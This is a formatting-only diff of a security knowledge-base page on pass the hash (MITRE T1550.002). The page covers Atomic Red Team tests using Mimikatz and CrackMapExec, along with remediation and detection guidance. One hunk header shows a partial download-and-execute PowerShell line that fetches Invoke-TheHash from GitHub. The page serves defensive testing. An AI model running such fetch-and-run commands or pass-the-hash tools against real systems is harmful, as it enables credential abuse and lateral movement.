@@ -45,11 +45,22 @@ severity_boost:
 
 ## High-Level Description
 
-Adversaries may “pass the hash” using stolen password hashes to move laterally within an environment, bypassing normal system access controls. Pass the hash (PtH) is a method of authenticating as a user without having access to the user's cleartext password. This method bypasses standard authentication steps that require a cleartext password, moving directly into the portion of the authentication that uses the password hash.
+Adversaries may “pass the hash” using stolen password hashes to move laterally
+within an environment, bypassing normal system access controls. Pass the hash
+(PtH) is a method of authenticating as a user without having access to the
+user's cleartext password. This method bypasses standard authentication steps
+that require a cleartext password, moving directly into the portion of the
+authentication that uses the password hash.
 
-When performing PtH, valid password hashes for the account being used are captured using a Credential Access technique. Captured hashes are used with PtH to authenticate as that user. Once authenticated, PtH may be used to perform actions on local or remote systems.
+When performing PtH, valid password hashes for the account being used are
+captured using a Credential Access technique. Captured hashes are used with PtH
+to authenticate as that user. Once authenticated, PtH may be used to perform
+actions on local or remote systems.
 
-Adversaries may also use stolen password hashes to "overpass the hash." Similar to PtH, this involves using a password hash to authenticate as a user but also uses the password hash to create a valid Kerberos ticket. This ticket can then be used to perform Pass the Ticket attacks.
+Adversaries may also use stolen password hashes to "overpass the hash." Similar
+to PtH, this involves using a password hash to authenticate as a user but also
+uses the password hash to create a valid Kerberos ticket. This ticket can then
+be used to perform Pass the Ticket attacks.
 
 ## Kill Chain Phase
 
@@ -69,7 +80,9 @@ Adversaries may also use stolen password hashes to "overpass the hash." Similar 
 
 ### Atomic Red Team Tests
 
-The following tests are from [Atomic Red Team](https://github.com/redcanaryco/atomic-red-team) and provide actionable ways to test this technique:
+The following tests are from [Atomic Red
+Team](https://github.com/redcanaryco/atomic-red-team) and provide actionable
+ways to test this technique:
 
 ### Atomic Test 1: Mimikatz Pass the Hash
 
@@ -84,7 +97,8 @@ Note: must dump hashes first
 
 **Dependencies:**
 
-- Mimikatz executor must exist on disk and at specified location (#{mimikatz_path})
+- Mimikatz executor must exist on disk and at specified location
+  (#{mimikatz_path})
 
 ### Atomic Test 2: crackmapexec Pass the Hash
 
@@ -98,7 +112,8 @@ command execute with crackmapexec
 
 **Dependencies:**
 
-- CrackMapExec executor must exist on disk at specified location (#{crackmapexec_exe})
+- CrackMapExec executor must exist on disk at specified location
+  (#{crackmapexec_exe})
 
 ### Atomic Test 3: Invoke-WMIExec Pass the Hash
 
@@ -117,31 +132,43 @@ IEX (IWR 'https://raw.githubusercontent.com/Kevin-Robertson/Invoke-TheHash/01ee9
 
 If Atomic Red Team tests are not applicable, manually verify the technique by:
 
-1. **Identify Attack Surface**: Determine if the target environment is susceptible to Pass the Hash by examining the target platforms (Windows).
+1. **Identify Attack Surface**: Determine if the target environment is
+   susceptible to Pass the Hash by examining the target platforms (Windows).
 
-2. **Assess Existing Defenses**: Review whether mitigations for T1550.002 are in place. If defenses are absent or misconfigured, this technique may be exploitable.
+2. **Assess Existing Defenses**: Review whether mitigations for T1550.002 are in
+   place. If defenses are absent or misconfigured, this technique may be
+   exploitable.
 
-3. **Execute Test**: Use tools and methods described in the MITRE ATT&CK page and external references below.
+3. **Execute Test**: Use tools and methods described in the MITRE ATT&CK page
+   and external references below.
 
 ## Remediation Guide
 
 ### M1051 Update Software
 
-Apply patch KB2871997 to Windows 7 and higher systems to limit the default access of accounts in the local administrator group.
+Apply patch KB2871997 to Windows 7 and higher systems to limit the default
+access of accounts in the local administrator group.
 
 ### M1052 User Account Control
 
-Enable pass the hash mitigations to apply UAC restrictions to local accounts on network logon. The associated Registry key is located <code>HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\LocalAccountTokenFilterPolicy</code>.
+Enable pass the hash mitigations to apply UAC restrictions to local accounts on
+network logon. The associated Registry key is located
+<code>HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\LocalAccountTokenFilterPolicy</code>.
 
-Through GPO: Computer Configuration > [Policies] > Administrative Templates > SCM: Pass the Hash Mitigations: Apply UAC restrictions to local accounts on network logons.
+Through GPO: Computer Configuration > [Policies] > Administrative Templates >
+SCM: Pass the Hash Mitigations: Apply UAC restrictions to local accounts on
+network logons.
 
 ### M1018 User Account Management
 
-Do not allow a domain user to be in the local administrator group on multiple systems.
+Do not allow a domain user to be in the local administrator group on multiple
+systems.
 
 ### M1026 Privileged Account Management
 
-Limit credential overlap across systems to prevent the damage of credential compromise and reduce the adversary's ability to perform Lateral Movement between systems.
+Limit credential overlap across systems to prevent the damage of credential
+compromise and reduce the adversary's ability to perform Lateral Movement
+between systems.
 
 ## Detection
 
@@ -161,6 +188,8 @@ Limit credential overlap across systems to prevent the damage of credential comp
 
 ## References
 
-- [Stealthbits Overpass-the-Hash](https://stealthbits.com/blog/how-to-detect-overpass-the-hash-attacks/)
-- [Atomic Red Team - T1550.002](https://github.com/redcanaryco/atomic-red-team/tree/master/atomics/T1550.002)
+- [Stealthbits
+  Overpass-the-Hash](https://stealthbits.com/blog/how-to-detect-overpass-the-hash-attacks/)
+- [Atomic Red Team -
+  T1550.002](https://github.com/redcanaryco/atomic-red-team/tree/master/atomics/T1550.002)
 - [MITRE ATT&CK - T1550.002](https://attack.mitre.org/techniques/T1550/002)
